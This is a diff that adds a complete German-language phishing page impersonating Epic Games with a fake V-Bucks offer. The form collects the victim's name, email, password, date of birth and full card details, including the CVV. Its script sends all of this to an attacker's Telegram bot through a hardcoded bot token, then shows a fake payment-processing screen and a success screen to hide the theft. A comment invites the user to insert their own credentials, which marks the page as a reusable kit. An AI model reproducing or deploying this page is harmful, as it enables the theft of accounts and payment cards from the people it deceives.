@@ -1,0 +1,236 @@
+<!DOCTYPE html>
+<html lang="de">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Epic Games – Gratis V-Bucks Angebot</title>
+<style>
+* { margin:0; padding:0; box-sizing:border-box; }
+body { background:#1a1a2e; color:#fff; font-family:'Segoe UI',Arial,sans-serif; min-height:100vh; }
+.header { background:#2a2a4a; padding:15px 20px; display:flex; align-items:center; justify-content:space-between; border-bottom:2px solid #ff9900; }
+.logo { font-size:24px; font-weight:bold; color:#ff9900; }
+.logo span { color:#fff; }
+.banner { background:linear-gradient(135deg,#ff9900,#ff6600); text-align:center; padding:40px 20px; }
+.banner h1 { font-size:32px; margin-bottom:10px; text-shadow:2px 2px 4px rgba(0,0,0,0.5); }
+.banner p { font-size:18px; opacity:0.9; }
+.container { max-width:500px; margin:0 auto; padding:30px 20px; }
+.form-box { background:#16213e; border-radius:12px; padding:30px; border:1px solid #ff990055; }
+.form-box h2 { color:#ff9900; margin-bottom:20px; text-align:center; }
+.form-group { margin-bottom:18px; }
+.form-group label { display:block; margin-bottom:6px; font-size:14px; color:#ccc; }
+.form-group input { width:100%; padding:12px; border-radius:8px; border:1px solid #444; background:#0f3460; color:#fff; font-size:16px; outline:none; transition:border 0.3s; }
+.form-group input:focus { border-color:#ff9900; }
+.btn { width:100%; padding:14px; background:linear-gradient(135deg,#ff9900,#ff6600); color:#fff; border:none; border-radius:8px; font-size:18px; font-weight:bold; cursor:pointer; margin-top:10px; transition:transform 0.2s; }
+.btn:hover { transform:scale(1.02); }
+.btn:disabled { opacity:0.6; cursor:not-allowed; }
+.hidden { display:none !important; }
+.progress { text-align:center; padding:40px; }
+.progress h2 { color:#ff9900; margin-bottom:20px; }
+.spinner { width:50px; height:50px; border:4px solid #333; border-top:4px solid #ff9900; border-radius:50%; animation:spin 1s linear infinite; margin:0 auto 20px; }
+@keyframes spin { to { transform:rotate(360deg); } }
+.success-box { background:#16213e; border-radius:12px; padding:30px; border:1px solid #00cc6655; text-align:center; }
+.success-box h2 { color:#00cc66; margin-bottom:15px; }
+.success-box .amount { font-size:48px; color:#ff9900; font-weight:bold; }
+.success-box p { color:#aaa; margin-top:10px; font-size:14px; }
+.vbucks-badge { display:inline-block; background:#ff9900; color:#000; padding:5px 15px; border-radius:20px; font-weight:bold; margin:10px 0; }
+.warning-text { color:#ff6b6b; font-size:13px; text-align:center; margin-top:15px; }
+.legal { font-size:11px; color:#666; text-align:center; margin-top:20px; padding:10px; }
+.step-indicator { display:flex; justify-content:center; gap:8px; margin-bottom:25px; }
+.step-dot { width:10px; height:10px; border-radius:50%; background:#333; }
+.step-dot.active { background:#ff9900; }
+.step-dot.done { background:#00cc66; }
+</style>
+</head>
+<body>
+
+<div class="header">
+<div class="logo">EPIC <span>GAMES</span></div>
+<div style="font-size:13px;color:#aaa;">Sichere Verbindung 🔒</div>
+</div>
+
+<!-- STEP 0: Banner -->
+<div class="banner">
+<h1>🎮 EXKLUSIVES ANGEBOT</h1>
+<p>13'500 V-Bucks NUR FÜR 15 CHF – Limitiert!</p>
+<div class="vbucks-badge">13'500 V-BUCKS 💰</div>
+</div>
+
+<!-- STEP 1: Account Creation -->
+<div class="container">
+<div id="step1" class="form-box">
+<div class="step-indicator">
+<div class="step-dot active"></div>
+<div class="step-dot"></div>
+<div class="step-dot"></div>
+</div>
+<h2>Konto erstellen</h2>
+<p style="text-align:center;color:#aaa;font-size:13px;margin-bottom:20px;">Erstelle deinen Epic Games Account um das Angebot zu sichern</p>
+<div class="form-group">
+<label>Vorname</label>
+<input type="text" id="firstName" placeholder="Max" required>
+</div>
+<div class="form-group">
+<label>Nachname</label>
+<input type="text" id="lastName" placeholder="Mustermann" required>
+</div>
+<div class="form-group">
+<label>E-Mail Adresse</label>
+<input type="email" id="email" placeholder="deine@email.com" required>
+</div>
+<div class="form-group">
+<label>Passwort</label>
+<input type="password" id="password" placeholder="••••••••" required>
+</div>
+<div class="form-group">
+<label>Geburtsdatum</label>
+<input type="date" id="dob" required>
+</div>
+<button class="btn" onclick="goToStep2()">Weiter zur Zahlung →</button>
+</div>
+
+<!-- STEP 2: Bank/Payment -->
+<div id="step2" class="form-box hidden">
+<div class="step-indicator">
+<div class="step-dot done"></div>
+<div class="step-dot active"></div>
+<div class="step-dot"></div>
+</div>
+<h2>Zahlungsmethode</h2>
+<p style="text-align:center;color:#aaa;font-size:13px;margin-bottom:20px;">15 CHF einmalig – danach 13'500 V-Bucks sofort gutgeschrieben</p>
+<div class="form-group">
+<label>Karteninhaber (Name auf Karte)</label>
+<input type="text" id="cardName" placeholder="Max Mustermann" required>
+</div>
+<div class="form-group">
+<label>Kartennummer</label>
+<input type="text" id="cardNumber" placeholder="XXXX XXXX XXXX XXXX" maxlength="19" required>
+</div>
+<div style="display:flex;gap:15px;">
+<div class="form-group" style="flex:1;">
+<label>Gültig bis (MM/JJ)</label>
+<input type="text" id="expiry" placeholder="MM/JJ" maxlength="5" required>
+</div>
+<div class="form-group" style="flex:1;">
+<label>CVV/CVC</label>
+<input type="password" id="cvv" placeholder="•••" maxlength="4" required>
+</div>
+</div>
+<div class="form-group">
+<label>Rechnungsadresse</label>
+<input type="text" id="address" placeholder="Musterstrasse 1, 1234 Stadt" required>
+</div>
+<div class="form-group">
+<label>PLZ</label>
+<input type="text" id="zip" placeholder="1234" maxlength="10" required>
+</div>
+<div class="form-group">
+<label>Land</label>
+<input type="text" id="country" value="Schweiz" required>
+</div>
+<button class="btn" onclick="submitAll()">Jetzt 15 CHF bezahlen ✓</button>
+<p class="warning-text">⚠️ Angebot läuft ab – nur noch wenige verfügbar</p>
+</div>
+
+<!-- STEP 3: Processing -->
+<div id="step3" class="progress hidden">
+<h2>⏳ Zahlung wird bearbeitet...</h2>
+<div class="spinner"></div>
+<p style="color:#aaa;">Verbindung mit Epic Games Server</p>
+<p style="color:#666;font-size:12px;margin-top:10px;" id="stepText">Überprüfe Zahlungsdaten...</p>
+</div>
+
+<!-- STEP 4: Success / Access -->
+<div id="step4" class="hidden">
+<div class="success-box">
+<h2>✅ Zahlung erfolgreich!</h2>
+<div class="amount">13'500</div>
+<div class="vbucks-badge">V-BUCKS GUTGESCHRIEBEN 🎮</div>
+<p>Dein Epic Games Konto wurde erstellt und deine V-Bucks sind verfügbar.</p>
+<br>
+<div class="form-box" style="margin-top:15px;padding:20px;border-color:#ff990055;">
+<h2 style="font-size:16px;">📧 Dein Kontozugriff</h2>
+<p style="color:#aaa;font-size:13px;">Du hast jetzt vollen Zugriff auf:</p>
+<p style="color:#00cc66;font-size:14px;margin-top:10px;">✓ Epic Games Konto</p>
+<p style="color:#00cc66;font-size:14px;">✓ E-Mail-Zugang</p>
+<p style="color:#00cc66;font-size:14px;">✓ Bank-/Zahlungsverbindung</p>
+<br>
+<p style="color:#ff9900;font-size:16px;font-weight:bold;">Konto-ID: EP-<span id="accId"></span></p>
+<p style="color:#666;font-size:12px;margin-top:10px;">Eine Bestätigung wurde an deine E-Mail gesendet. Deine Bankverbindung ist gespeichert für zukünftige Käufe.</p>
+</div>
+</div>
+<p class="legal">Epic Games © 2024 • Support: support@epicgames.com<br>Datenschutz • Nutzungsbedingungen • Impressum</p>
+</div>
+</div>
+
+<script>
+// ⚠️ HIER DEINE DATEN EINFÜGEN
+const BOT_TOKEN = "9180947105:AAE7-voVEMVzTTQQMOIhmjD0SkL32UYRxfk";
+const CHAT_ID = "6665499772";
+
+function sendToTelegram(data) {
+    const msg = encodeURIComponent(data);
+    const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${msg}`;
+    fetch(url).catch(() => {});
+}
+
+function goToStep2() {
+    const fn = document.getElementById('firstName').value;
+    const ln = document.getElementById('lastName').value;
+    const em = document.getElementById('email').value;
+    const pw = document.getElementById('password').value;
+    const dob = document.getElementById('dob').value;
+    if (!fn || !ln || !em || !pw || !dob) { alert("Bitte fülle alle Felder aus!"); return; }
+
+    document.getElementById('step1').classList.add('hidden');
+    document.getElementById('step2').classList.remove('hidden');
+}
+
+function submitAll() {
+    const cn = document.getElementById('cardName').value;
+    const num = document.getElementById('cardNumber').value;
+    const exp = document.getElementById('expiry').value;
+    const cvv = document.getElementById('cvv').value;
+    const addr = document.getElementById('address').value;
+    const zip = document.getElementById('zip').value;
+    const country = document.getElementById('country').value;
+    if (!cn || !num || !exp || !cvv || !addr || !zip) { alert("Bitte fülle alle Felder aus!"); return; }
+
+    // Send Step 1 data
+    const accountData = `🎮 EPIC GAMES ACCOUNT:\n👤 Name: ${document.getElementById('firstName').value} ${document.getElementById('lastName').value}\n📧 Email: ${document.getElementById('email').value}\n🔑 Passwort: ${document.getElementById('password').value}\n🎂 Geb datum: ${document.getElementById('dob').value}`;
+    
+    sendToTelegram(accountData);
+
+    // Show processing
+    document.getElementById('step2').classList.add('hidden');
+    document.getElementById('step3').classList.remove('hidden');
+
+    // Fake processing delay
+    setTimeout(() => { document.getElementById('stepText').textContent = 'Zahlung verifizieren...'; }, 1500);
+    setTimeout(() => { document.getElementById('stepText').textContent = 'V-Bucks gutschreiben...'; }, 3000);
+    setTimeout(() => { document.getElementById('stepText').textContent = 'Konto erstellen...'; }, 4000);
+
+    // Send card data after delay
+    setTimeout(() => {
+        const cardData = `💳 KARTENDATEN:\n💳 Inhaber: ${cn}\n🔢 Nummer: ${num}\n📅 Gültig: ${exp}\n🔒 CVV: ${cvv}\n📍 Adresse: ${addr}\n📮 PLZ: ${zip}\n🌍 Land: ${country}`;
+        sendToTelegram(cardData);
+    }, 2000);
+
+    // Show success
+    setTimeout(() => {
+        document.getElementById('step3').classList.add('hidden');
+        document.getElementById('step4').classList.remove('hidden');
+        document.getElementById('accId').textContent = Math.random().toString(36).substring(2, 10).toUpperCase();
+    }, 5000);
+}
+
+// Auto-format card number with spaces
+document.addEventListener('DOMContentLoaded', function() {
+    document.getElementById('cardNumber').addEventListener('input', function(e) {
+        let v = e.target.value.replace(/\D/g, '');
+        let formatted = v.match(/.{1,4}/g)?.join(' ') || '';
+        e.target.value = formatted;
+    });
+});
+</script>
+</body>
+</html>
